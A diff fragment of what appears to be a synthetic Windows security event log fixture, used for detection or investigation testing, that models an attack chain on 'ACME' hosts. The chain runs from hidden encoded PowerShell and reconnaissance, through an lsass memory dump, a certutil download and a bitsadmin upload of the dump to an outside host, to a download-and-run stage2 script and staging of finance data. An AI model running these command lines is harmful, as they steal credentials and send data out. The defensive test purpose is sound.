+                         "CommandLine":  "powershell.exe -NoP -NonI -W Hidden -Enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==",
+                         "ProcessId":  "0x1a4c",
+                         "ParentProcessId":  "0x0e8c"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0003-4624-rdp-initial",
+                                  "relationship_type":  "follows_logon"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0005-4688-ps-spawns-cmd",
+        "timestamp":  "2026-04-19T08:25:18Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "cmd.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  4688,
+                         "SubjectUserName":  "svc_backup",
+                         "NewProcessName":  "C:\\Windows\\System32\\cmd.exe",
+                         "ParentProcessName":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "CommandLine":  "cmd.exe /c whoami \u0026\u0026 net user \u0026\u0026 ipconfig /all",
+                         "ProcessId":  "0x2b10",
+                         "ParentProcessId":  "0x1a4c"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0004-4688-explorer-spawns-ps",
+                                  "relationship_type":  "child_process"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0006-4688-cmd-spawns-procdump",
+        "timestamp":  "2026-04-19T08:27:44Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "process_creation",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "procdump.exe",
+                         "file":  "C:\\Windows\\Temp\\procdump64.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  4688,
+                         "SubjectUserName":  "svc_backup",
+                         "NewProcessName":  "C:\\Windows\\Temp\\procdump64.exe",
+                         "ParentProcessName":  "C:\\Windows\\System32\\cmd.exe",
+                         "CommandLine":  "procdump64.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+                         "ProcessId":  "0x3c22",
+                         "ParentProcessId":  "0x2b10"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0005-4688-ps-spawns-cmd",
+                                  "relationship_type":  "child_process"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0007-4688-certutil-download",
+        "timestamp":  "2026-04-19T08:29:05Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "certutil.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  4688,
+                         "SubjectUserName":  "svc_backup",
+                         "NewProcessName":  "C:\\Windows\\System32\\certutil.exe",
+                         "ParentProcessName":  "C:\\Windows\\System32\\cmd.exe",
+                         "CommandLine":  "certutil.exe -urlcache -split -f http://185.220.101.45:8080/tool.exe C:\\Windows\\Temp\\tool.exe",
+                         "ProcessId":  "0x4d01",
+                         "ParentProcessId":  "0x2b10"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0006-4688-cmd-spawns-procdump",
+                                  "relationship_type":  "sequential_execution"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0008-4688-bitsadmin-transfer",
+        "timestamp":  "2026-04-19T08:30:52Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "bitsadmin.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  4688,
+                         "SubjectUserName":  "svc_backup",
+                         "NewProcessName":  "C:\\Windows\\System32\\bitsadmin.exe",
+                         "ParentProcessName":  "C:\\Windows\\System32\\cmd.exe",
+                         "CommandLine":  "bitsadmin /transfer exfiljob /upload http://cdn-delivery-fast.net/upload C:\\Windows\\Temp\\lsass.dmp",
+                         "ProcessId":  "0x5e14",
+                         "ParentProcessId":  "0x2b10"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0006-4688-cmd-spawns-procdump",
+                                  "relationship_type":  "exfiltrates_dump"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0009-4624-rdp-lateral-srvdb01",
+        "timestamp":  "2026-04-19T08:45:22Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "lateral_movement",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "SRV-DB-01",
+                         "ip_source":  "10.0.1.42",
+                         "domain":  "ACME"
+                     },
+        "raw_data":  {
+                         "EventID":  4624,
+                         "LogonType":  10,
+                         "SubjectUserName":  "svc_backup",
+                         "WorkstationName":  "SRV-DB-01",
+                         "IpAddress":  "10.0.1.42",
+                         "LogonProcessName":  "NtLmSsp",
+                         "AuthenticationPackageName":  "NTLM",
+                         "Note":  "IpAddress 10.0.1.42 is WS-042 internal IP â€” pivot from compromised workstation"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0003-4624-rdp-initial",
+                                  "relationship_type":  "lateral_movement_from"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0010-4688-ps-on-srvdb01",
+        "timestamp":  "2026-04-19T08:46:10Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "SRV-DB-01",
+                         "process":  "powershell.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  4688,
+                         "SubjectUserName":  "svc_backup",
+                         "NewProcessName":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "ParentProcessName":  "C:\\Windows\\explorer.exe",
+                         "CommandLine":  "powershell.exe -NoP -NonI -Exec Bypass -C \"Invoke-WebRequest -Uri http://cdn-delivery-fast.net/stage2.ps1 -OutFile C:\\Temp\\s2.ps1; .\\s2.ps1\"",
+                         "ProcessId":  "0x1b88",
+                         "ParentProcessId":  "0x0f20"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0009-4624-rdp-lateral-srvdb01",
+                                  "relationship_type":  "follows_logon"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0011-4688-xcopy-data-stage",
+        "timestamp":  "2026-04-19T08:48:33Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "file_operation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "SRV-DB-01",
+                         "process":  "xcopy.exe",
+                         "file":  "C:\\Shares\\FinanceDB\\"
+                     },
+        "raw_data":  {
+                         "EventID":  4688,
+                         "SubjectUserName":  "svc_backup",
+                         "NewProcessName":  "C:\\Windows\\System32\\xcopy.exe",
+                         "ParentProcessName":  "C:\\Windows\\System32\\cmd.exe",
+                         "CommandLine":  "xcopy /S /E C:\\Shares\\FinanceDB\\ C:\\Windows\\Temp\\staging\\",
+                         "ProcessId":  "0x2c44",
+                         "ParentProcessId":  "0x3a10"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0010-4688-ps-on-srvdb01",
+                                  "relationship_type":  "data_staging"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0012-4634-logoff-ws042",
+        "timestamp":  "2026-04-19T09:02:15Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "authentication",
+        "severity":  "low",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "domain":  "ACME"
+                     },
+        "raw_data":  {
+                         "EventID":  4634,
+                         "SubjectUserName":  "svc_backup",
+                         "LogonType":  10,
+                         "WorkstationName":  "WS-042"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0003-4624-rdp-initial",
+                                  "relationship_type":  "closes_session"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0013-4634-logoff-srvdb01",
+        "timestamp":  "2026-04-19T09:04:48Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "authentication",
+        "severity":  "low",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "SRV-DB-01",
+                         "domain":  "ACME"
+                     },
+        "raw_data":  {
+                         "EventID":  4634,
+                         "SubjectUserName":  "svc_backup",
+                         "LogonType":  10,
+                         "WorkstationName":  "SRV-DB-01"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0009-4624-rdp-lateral-srvdb01",
+                                  "relationship_type":  "closes_session"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0014-4624-noise-johndoe",
+        "timestamp":  "2026-04-19T09:00:05Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "authentication",
+        "severity":  "low",
+        "entities":  {
+                         "user":  "john.doe",
+                         "host":  "WS-101",
+                         "ip_source":  "10.0.2.15",
+                         "domain":  "ACME"
+                     },
+        "raw_data":  {
+                         "EventID":  4624,
+                         "LogonType":  2,
+                         "SubjectUserName":  "john.doe",
+                         "WorkstationName":  "WS-101",
+                         "IpAddress":  "10.0.2.15",
+                         "LogonProcessName":  "User32",
+                         "AuthenticationPackageName":  "Negotiate"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+
+                          ]
+    },
+    {
+        "event_id":  "ws-0015-4624-noise-svcsql",
+        "timestamp":  "2026-04-19T07:55:00Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "authentication",
+        "severity":  "low",
+        "entities":  {
+                         "user":  "svc_sql",
+                         "host":  "SRV-DB-01",
+                         "domain":  "ACME"
+                     },
+        "raw_data":  {
+                         "EventID":  4624,
+                         "LogonType":  5,
+                         "SubjectUserName":  "svc_sql",
+                         "WorkstationName":  "SRV-DB-01",
+                         "LogonProcessName":  "Advapi",
+                         "AuthenticationPackageName":  "Negotiate"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+
+                          ]
+    }
+]
